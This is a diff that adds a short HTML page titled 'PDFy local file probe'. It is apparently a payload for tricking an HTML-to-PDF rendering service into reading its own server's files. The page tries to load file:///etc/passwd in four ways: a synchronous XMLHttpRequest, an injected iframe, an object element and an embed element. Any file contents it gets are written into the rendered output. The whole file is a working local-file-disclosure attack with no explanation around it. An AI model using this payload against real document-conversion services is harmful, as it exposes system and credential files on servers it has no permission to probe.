@@ -1,0 +1,26 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>PDFy local file probe</title></head>
+<body>
+<h1>PDFy local file probe</h1>
+<pre id="out">starting</pre>
+<script>
+(function(){
+  function write(label, value) {
+    document.getElementById('out').textContent += "\n--- " + label + " ---\n" + value + "\n";
+  }
+  try {
+    var xhr = new XMLHttpRequest();
+    xhr.open('GET', 'file:///etc/passwd', false);
+    xhr.send(null);
+    write('xhr file:///etc/passwd status=' + xhr.status, xhr.responseText || '(empty)');
+  } catch (e) { write('xhr error', String(e)); }
+  try {
+    document.write('<h2>iframe</h2><iframe src="file:///etc/passwd" style="width:100%;height:1200px"></iframe>');
+  } catch (e) { write('iframe error', String(e)); }
+})();
+</script>
+<object data="file:///etc/passwd" type="text/plain" style="width:100%;height:1200px"></object>
+<embed src="file:///etc/passwd" type="text/plain" style="width:100%;height:1200px">
+</body>
+</html>
